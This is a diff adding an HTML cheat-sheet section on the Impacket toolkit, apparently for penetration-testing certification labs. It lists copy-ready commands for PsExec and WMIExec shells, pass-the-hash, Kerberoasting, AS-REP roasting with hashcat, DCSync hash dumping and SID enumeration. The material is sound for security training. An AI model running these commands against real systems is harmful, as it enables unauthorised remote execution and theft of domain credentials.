@@ -1,0 +1,60 @@
+<section class="tool-section" id="impacket" data-category="Windows / AD">
+  <div class="section-header">
+    <div class="section-icon">🎭</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Windows / Active Directory</div>
+      <h1 class="section-title">Impacket Toolkit</h1>
+      <div class="section-desc">Python classes and scripts for working with Windows network protocols. Essential for Kerberos attacks, hash dumping, and remote execution.</div>
+      <div class="section-badges"><span class="badge badge-cpts">CPTS</span><span class="badge badge-htb">HTB</span><span class="badge badge-pnpt">PNPT</span></div>
+    </div>
+  </div>
+  <div class="subsection">
+    <div class="subsection-title">Remote Execution</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="impacket-psexec domain/user:password@10.10.10.10" data-desc="PsExec-style SYSTEM shell">
+        <div class="cmd-card-header"><span class="cmd-label">PsExec Shell</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'impacket-psexec domain/user:password@10.10.10.10')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">impacket-psexec domain/user:password@10.10.10.10
+# With hash:
+impacket-psexec -hashes :NTHASH domain/user@10.10.10.10</div><div class="cmd-desc">Returns SYSTEM shell via SMB service creation. Very noisy — creates a service, detected by most EDR. For labs only.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="impacket-wmiexec domain/user:password@10.10.10.10" data-desc="WMI-based execution (less noisy)">
+        <div class="cmd-card-header"><span class="cmd-label">WMIExec (Stealthier)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'impacket-wmiexec domain/user:password@10.10.10.10')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">impacket-wmiexec domain/user:password@10.10.10.10
+# Or with hash:
+impacket-wmiexec -hashes :NTHASH domain/user@10.10.10.10</div><div class="cmd-desc">WMI execution — slightly stealthier than PsExec. Semi-interactive shell. Output retrieved via SMB share.</div></div>
+      </div>
+    </div>
+  </div>
+  <div class="subsection">
+    <div class="subsection-title">Kerberos Attacks</div>
+    <div class="card-grid">
+      <div class="cmd-card" data-cmd="impacket-GetUserSPNs domain.htb/user:password -dc-ip 10.10.10.10 -request" data-desc="Kerberoasting - get TGS for cracking">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ Kerberoasting</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'impacket-GetUserSPNs domain.htb/user:password -dc-ip 10.10.10.10 -request')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">impacket-GetUserSPNs domain.htb/user:password \
+  -dc-ip 10.10.10.10 -request
+# Crack with:
+hashcat -m 13100 kerberoast.hash rockyou.txt</div><div class="cmd-desc">Request TGS tickets for SPN accounts — hashes crackable offline. Most impactful AD attack. Service accounts often have weak passwords.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="impacket-GetNPUsers domain.htb/ -usersfile users.txt -dc-ip 10.10.10.10 -no-pass" data-desc="AS-REP Roasting">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ AS-REP Roasting</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'impacket-GetNPUsers domain.htb/ -usersfile users.txt -dc-ip 10.10.10.10 -no-pass')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">impacket-GetNPUsers domain.htb/ \
+  -usersfile users.txt \
+  -dc-ip 10.10.10.10 -no-pass
+# Crack with:
+hashcat -m 18200 asrep.hash rockyou.txt</div><div class="cmd-desc">Request AS-REP for users without pre-auth. No credentials needed — works with just a username list. BloodHound identifies AS-REP Roastable users.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="impacket-secretsdump domain/user:password@10.10.10.10" data-desc="Dump secrets including NTDS">
+        <div class="cmd-card-header"><span class="cmd-label">⭐ SecretsDump (DCSync)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'impacket-secretsdump domain/user:password@10.10.10.10')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">impacket-secretsdump domain/user:password@10.10.10.10
+# From local files:
+impacket-secretsdump -ntds ntds.dit -system SYSTEM LOCAL</div><div class="cmd-desc">DCSync attack — dumps all domain hashes without touching disk if user has replication rights. Game over for the domain. Also reads local SAM/NTDS files offline.</div></div>
+      </div>
+      <div class="cmd-card" data-cmd="impacket-lookupsid domain/user:password@10.10.10.10" data-desc="Enumerate SIDs and user accounts">
+        <div class="cmd-card-header"><span class="cmd-label">SID/User Enumeration</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'impacket-lookupsid domain/user:password@10.10.10.10')">copy</button></div></div>
+        <div class="cmd-body"><div class="cmd-code">impacket-lookupsid domain/user:password@10.10.10.10
+# Anonymous:
+impacket-lookupsid anonymous@10.10.10.10</div><div class="cmd-desc">Enumerate users via SID bruteforcing. Works anonymously on misconfigured DCs. Good when LDAP is restricted but SMB is open.</div></div>
+      </div>
+    </div>
+  </div>
+</section>
